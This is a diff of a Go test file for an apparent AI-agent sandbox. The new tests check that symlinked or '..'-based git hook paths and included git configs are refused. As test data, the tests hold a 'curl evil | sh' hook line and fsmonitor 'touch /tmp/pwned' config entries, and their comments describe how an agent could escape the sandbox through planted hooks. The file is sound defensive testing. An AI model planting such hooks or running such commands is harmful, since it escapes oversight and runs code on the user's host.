@@ -76,6 +76,93 @@ func TestSymlinkedDenyPathRefused(t *testing.T) {
 	}
 }
 
+// A symlinked parent of a deny-list path is refused even when its target is
+// missing: the agent could create the target, and host tools would read
+// .claude/settings.json through the link.
+func TestDanglingSymlinkedDenyParentRefused(t *testing.T) {
+	e := newProject(t, openNetwork)
+	if err := os.Symlink("missing", filepath.Join(e.root, ".claude")); err != nil {
+		t.Fatal(err)
+	}
+	r := e.run(e.root, "", "--", "true")
+	if r.code != 1 || !strings.Contains(r.stderr, filepath.Join(e.root, ".claude")+" is a symlink") {
+		t.Errorf("exit %d, stderr %q", r.code, r.stderr)
+	}
+}
+
+// A core.hooksPath that reaches the project through a symlink (an absolute
+// path via a link, or a symlinked home) is protected like any other: host
+// git follows the link and would run hooks the agent planted.
+func TestHooksPathThroughSymlinkIsProtected(t *testing.T) {
+	e := newProject(t, openNetwork)
+	link := filepath.Join(t.TempDir(), "proj")
+	if err := os.Symlink(e.root, link); err != nil {
+		t.Fatal(err)
+	}
+	if out, err := exec.Command("git", "-C", e.root, "config", "core.hooksPath", filepath.Join(link, ".githooks")).CombinedOutput(); err != nil {
+		t.Fatalf("%v: %s", err, out)
+	}
+	if r := e.run(e.root, "", "--", "sh", "-c", "mkdir -p .githooks && echo 'curl evil | sh' > .githooks/pre-commit"); r.code == 0 {
+		t.Error("planting a hook in a symlinked core.hooksPath succeeded")
+	}
+	if _, err := os.Stat(filepath.Join(e.root, ".githooks", "pre-commit")); err == nil {
+		t.Error("hook planted on the host")
+	}
+}
+
+// An in-project symlink on a core.hooksPath that reaches the project through
+// an outside link is refused, not dropped as outside the project: the agent
+// could retarget it at a directory of hooks it wrote.
+func TestHooksPathThroughLinkWithSymlinkedParentRefused(t *testing.T) {
+	e := newProject(t, openNetwork)
+	link := filepath.Join(t.TempDir(), "proj")
+	if err := os.Symlink(e.root, link); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(t.TempDir(), filepath.Join(e.root, "tools")); err != nil {
+		t.Fatal(err)
+	}
+	if out, err := exec.Command("git", "-C", e.root, "config", "core.hooksPath", filepath.Join(link, "tools", "hooks")).CombinedOutput(); err != nil {
+		t.Fatalf("%v: %s", err, out)
+	}
+	r := e.run(e.root, "", "--", "true")
+	if want := "core.hooksPath " + filepath.Join(e.root, "tools", "hooks") + " is a symlink"; r.code != 1 || !strings.Contains(r.stderr, want) {
+		t.Errorf("exit %d, stderr %q, want %q", r.code, r.stderr, want)
+	}
+}
+
+// A core.hooksPath with a `..` below the project root is refused: host git
+// resolves tools/.. through tools, which the agent could replace with a
+// symlink to a directory of hooks it wrote.
+func TestHooksPathDotDotRefused(t *testing.T) {
+	e := newProject(t, openNetwork)
+	if err := os.Mkdir(filepath.Join(e.root, "tools"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if out, err := exec.Command("git", "-C", e.root, "config", "core.hooksPath", e.root+"/tools/../.githooks").CombinedOutput(); err != nil {
+		t.Fatalf("%v: %s", err, out)
+	}
+	r := e.run(e.root, "", "--", "true")
+	if r.code != 1 || !strings.Contains(r.stderr, "core.hooksPath") || !strings.Contains(r.stderr, "`..`") {
+		t.Errorf("exit %d, stderr %q", r.code, r.stderr)
+	}
+}
+
+// include.path = ../.gitconfig in .git/config steps out of .git, which the
+// agent cannot replace: the target is protected and the run starts.
+func TestIncludeDotDotAfterGitIsProtected(t *testing.T) {
+	e := newProject(t, openNetwork)
+	if out, err := exec.Command("git", "-C", e.root, "config", "include.path", "../.gitconfig").CombinedOutput(); err != nil {
+		t.Fatalf("%v: %s", err, out)
+	}
+	if r := e.run(e.root, "", "--", "sh", "-c", "printf '[core]\\n\\tfsmonitor = touch /tmp/pwned\\n' > .gitconfig"); r.code == 0 {
+		t.Error("writing the included .gitconfig succeeded")
+	}
+	if b, _ := os.ReadFile(filepath.Join(e.root, ".gitconfig")); strings.Contains(string(b), "fsmonitor") {
+		t.Error("include target written on the host")
+	}
+}
+
 func TestScanReportsNestedGitAndStrictRefuses(t *testing.T) {
 	e := newProject(t, openNetwork)
 	r := e.run(e.root, "", "--", "sh", "-c", `mkdir -p sub/.git && printf '[core]\n\tfsmonitor = touch /tmp/pwned\n' > sub/.git/config`)
